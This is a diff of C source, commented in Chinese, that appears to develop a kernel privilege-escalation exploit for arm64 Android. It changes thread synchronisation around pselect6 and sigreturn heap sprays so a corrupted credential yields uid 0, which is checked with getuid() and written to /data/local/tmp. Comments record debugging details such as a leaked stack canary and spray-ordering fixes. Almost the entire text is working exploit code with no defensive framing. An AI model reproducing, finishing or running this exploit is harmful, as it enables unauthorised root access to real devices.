@@ -149,7 +149,7 @@ static volatile int g_t1_go, g_t1_owns_l, g_t1_blocked_m1;
 static volatile int g_t2_go, g_t2_owns_m1, g_t2_done, g_t2_ret;
 static volatile int g_w_owns_bf, g_w_owns_m2, g_w_queued, g_w_returned, g_w_ret;
 static volatile uint64_t g_fx2_bits, g_fx2_cred;
-static volatile int g_fx2_go, g_fx2_uid = -12345;
+static volatile int g_fx2_go, g_fx2_ok, g_fx2_uid = -12345;
 static volatile int g_stamp_go, g_w_stamped, g_stamp_ret, g_stamp_errno, g_stamp_rr;
 /* ★A173: rt_sigreturn 512B FP/SIMD 喷涂载体（sigframe.vregs 在 user uc+0x1e0） */
 static int g_sig_fill = 0;
@@ -1732,8 +1732,10 @@ static void stamp_waiter(void)
               struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
               long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
               g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno;
-              if (_k == 0) { g_w_stamped = 1; __sync_synchronize(); }
-          } }
+          }
+          /* ★A328: 只在**整个喷涂循环结束后**才放行 main —— 否则 main 会在下一轮 pselect
+           * 进行中触发，读到半新半旧的字段（KP：lock 读到 stack canary 0x5a064513d24a7800） */
+          g_w_stamped = 1; __sync_synchronize(); }
         if (getenv("G12_STAMP_MARK")) {   /* ★A283: 默认关闭 —— 喷涂后任何 mark() 都会冲掉喷涂区（A259） */
             char _b[112]; snprintf(_b, sizeof _b, "fx1 bits=%llx waiter=%llx lk=%llx tgt=%llx r=%d e=%d",
                   (unsigned long long)bits, (unsigned long long)waiter, (unsigned long long)lk,
@@ -2524,17 +2526,21 @@ static void *w_thr(void *a)
         /* ★A187: raise 与 park 之间不得有 syscall；park 用 pause()（真阻塞、浅帧），
          *        且此后**绝不进入 stamp_waiter()**（它的 syscall 会冲掉喷涂） */
         if (getenv("G12_PARK_SPIN")) {   /* A283: 纯用户态自旋 park —— pause() 的调度器帧会覆盖 waiter+0x00..0x27 */
-            if (getenv("G12_FX2_UID")) {   /* ★A324: 触发后由 W 补喷一次（把 pc clobber 掉的 uid 清零）再 getuid() */
+            if (getenv("G12_FX2_UID")) {   /* ★A327: W 补喷（清掉 pc clobber 的 uid）→ 放行 main 的 getuid() → 写文件 */
                 while (!g_fx2_go) __asm__ __volatile__("yield" ::: "memory");
                 if (getenv("G12_FX2_RESPRAY")) {
                     long _nf = 320; size_t _sz = 40;
                     unsigned char *_z = (unsigned char *)calloc(1, _sz * 3);
-                    if (_z) { struct timeval _tv; _tv.tv_sec = 0; _tv.tv_usec = 0;
-                        syscall(SYS_pselect6, (int)_nf, _z, _z + _sz, _z + 2 * _sz, &_tv, (void *)0);
+                    if (_z) { int _r2; struct timeval _tv; _tv.tv_sec = 0; _tv.tv_usec = 0;
+                        for (_r2 = 0; _r2 < 3; _r2++)
+                            syscall(SYS_pselect6, (int)_nf, _z, _z + _sz, _z + 2 * _sz, &_tv, (void *)0);
                         free(_z); }
                 }
-                g_fx2_uid = (int)syscall(SYS_getuid);
-                __sync_synchronize();
+                g_fx2_ok = 1; __sync_synchronize();          /* 告诉 main：uid 已清零 */
+                { int _w2; for (_w2 = 0; _w2 < 2000 && g_fx2_uid == -12345; _w2++) ms(1); }
+                { int _fd2 = open("/data/local/tmp/fx2_uid.txt", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+                  if (_fd2 >= 0) { char _o[64]; int _l2 = snprintf(_o, sizeof _o, "uid=%d\n", (int)g_fx2_uid);
+                      write(_fd2, _o, (size_t)_l2); close(_fd2); } }
             }
             g_w_stamped = 1; __sync_synchronize();
             for (;;) __asm__ __volatile__("yield" ::: "memory"); }
@@ -3022,11 +3028,12 @@ static int run_stage(uint64_t pc, uint64_t right)
             ms(2);
         }
         { char _b[64]; snprintf(_b, sizeof _b, "trig-loop n=%d done", _m); mark(_b); }
-        if (getenv("G12_FX2_UID")) {   /* ★A324: 放行 W 做 getuid() 并读回 */
+        if (getenv("G12_FX2_UID")) {   /* ★A327: main 只调一次 getuid()，之后**绝不再发起 syscall**（cred->security 是垃圾） */
             int _i2; g_fx2_go = 1; __sync_synchronize();
-            for (_i2 = 0; _i2 < 300 && g_fx2_uid == -12345; _i2++) ms(10);
-            { char _b[96]; snprintf(_b, sizeof _b, "fx2 uid=%d bits=%llx cred=%llx",
-                  (int)g_fx2_uid, (unsigned long long)g_fx2_bits, (unsigned long long)g_fx2_cred); mark(_b); }
+            for (_i2 = 0; _i2 < 3000 && !g_fx2_ok; _i2++) { long _k2; for (_k2 = 0; _k2 < 20000; _k2++) __asm__ __volatile__("yield" ::: "memory"); }
+            g_fx2_uid = (int)syscall(SYS_getuid);
+            __sync_synchronize();
+            for (;;) __asm__ __volatile__("yield" ::: "memory");
         }
         { int _f3 = open("/proc/self/comm", O_RDONLY);   /* ★A323: main 自己的 comm（g_task 通常就是 main） */
           if (_f3 >= 0) { char _c3[64]; int _n3 = (int)read(_f3, _c3, sizeof _c3 - 1);
